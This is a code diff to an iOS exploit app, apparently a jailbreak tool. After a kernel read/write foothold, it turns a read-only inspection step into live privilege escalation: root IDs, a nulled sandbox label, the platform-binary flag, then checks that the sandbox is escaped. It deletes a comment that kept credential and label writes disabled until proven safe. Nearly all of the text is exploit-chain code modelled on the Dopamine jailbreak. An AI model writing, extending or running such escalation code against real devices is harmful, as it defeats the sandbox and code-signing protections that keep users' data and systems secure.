@@ -370,34 +370,79 @@ typedef int (*sword_post_run_protected_fn)(int action, char *report,
 
     self.postBusy = YES;
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-        // Read-only diagnostics only. Do not call UNSANDBOX or VERIFY here:
-        // VERIFY also creates a /var/tmp file, and credential/label writes stay
-        // disabled until translation and alias safety are proven separately.
-        char inspectReport[8192] = {0};
+        // Step 1 - resolve offsets and the credential read-only. This prints the
+        // version/chip table result and the live-kernel probe report.
+        char inspectReport[16384] = {0};
         int inspectResult = runProtected(SWORD_POST_ACTION_INSPECT,
                                          inspectReport, sizeof(inspectReport));
         NSString *inspectText = [self stringFromReport:inspectReport
-                                             capacity:sizeof(inspectReport)];
+                                              capacity:sizeof(inspectReport)];
+
+        // Step 2 - elevate this process, exactly the way Dopamine's
+        // -[DOJailbreaker elevatePrivileges] does: uid/gid/svuid/svgid to 0,
+        // then the MAC label sandbox slot to -1, then CS_PLATFORM_BINARY.
+        char unsandboxReport[16384] = {0};
+        int unsandboxResult = runProtected(SWORD_POST_ACTION_UNSANDBOX,
+                                           unsandboxReport,
+                                           sizeof(unsandboxReport));
+        NSString *unsandboxText = [self stringFromReport:unsandboxReport
+                                                capacity:sizeof(unsandboxReport)];
+
+        // Step 3 - verify from the outside: ids, /var listing, a real write.
+        char verifyReport[16384] = {0};
+        int verifyFlags = runProtected(SWORD_POST_ACTION_VERIFY, verifyReport,
+                                       sizeof(verifyReport));
+        NSString *verifyText = [self stringFromReport:verifyReport
+                                             capacity:sizeof(verifyReport)];
+
+        // Step 4 - an out-of-container filesystem probe that only succeeds once
+        // the sandbox is really gone.
+        NSArray<NSString *> *varEntries = nil;
+        NSError *probeError = nil;
+        varEntries = [[NSFileManager defaultManager]
+            contentsOfDirectoryAtPath:@"/var" error:&probeError];
+        NSString *probeText = varEntries
+            ? [NSString stringWithFormat:@"/var listing succeeded, %lu entries\n",
+                                         (unsigned long)varEntries.count]
+            : [NSString stringWithFormat:@"/var listing failed: %@\n",
+                                         probeError.localizedDescription ?: @"unknown"];
+
         dispatch_async(dispatch_get_main_queue(), ^{
             self.postBusy = NO;
             [self.activityIndicator stopAnimating];
 
-            if (inspectResult == -1000) {
+            BOOL escaped = (verifyFlags & SWORD_VERIFY_ROOT_IDS) &&
+                           (verifyFlags & SWORD_VERIFY_VAR_WRITE);
+
+            if (unsandboxResult == -1000 || inspectResult == -1000) {
                 self.statusLabel.text =
-                    @"KRW OK — inspection transport failed; app stayed alive";
+                    @"KRW OK — transport aborted a post-KRW step; app stayed alive";
             }
-            else if (inspectResult < 0) {
+            else if (escaped) {
+                self.statusLabel.text = @"UNSANDBOXED — uid 0, /var writable";
+            }
+            else if (verifyFlags & SWORD_VERIFY_ROOT_IDS) {
+                self.statusLabel.text = @"root ids OK — sandbox still gating files";
+            }
+            else if (unsandboxResult < 0) {
                 self.statusLabel.text = [NSString stringWithFormat:
-                    @"KRW OK — inspection incomplete (%d)", inspectResult];
+                    @"KRW OK — elevation incomplete (%d)", unsandboxResult];
             }
             else {
-                self.statusLabel.text = @"KRW OK — read-only inspection complete";
+                self.statusLabel.text = @"KRW OK — elevation incomplete";
             }
 
             [self appendLog:[NSString stringWithFormat:
-                @"\n=== Read-only post-KRW inspection (result %d) ===\n%@\n",
+                @"\n=== Offset resolution and inspection (result %d) ===\n%@\n",
                 inspectResult, inspectText]];
-            [self appendLog:@"No credential or MAC-label write was attempted.\n"];
+            [self appendLog:[NSString stringWithFormat:
+                @"\n=== Privilege elevation (result %d) ===\n%@\n",
+                unsandboxResult, unsandboxText]];
+            [self appendLog:[NSString stringWithFormat:
+                @"\n=== Post-escape verification (flags %#x) ===\n%@\n",
+                verifyFlags, verifyText]];
+            [self appendLog:[NSString stringWithFormat:
+                @"\n=== Filesystem probe ===\n%@\n", probeText]];
         });
     });
 }
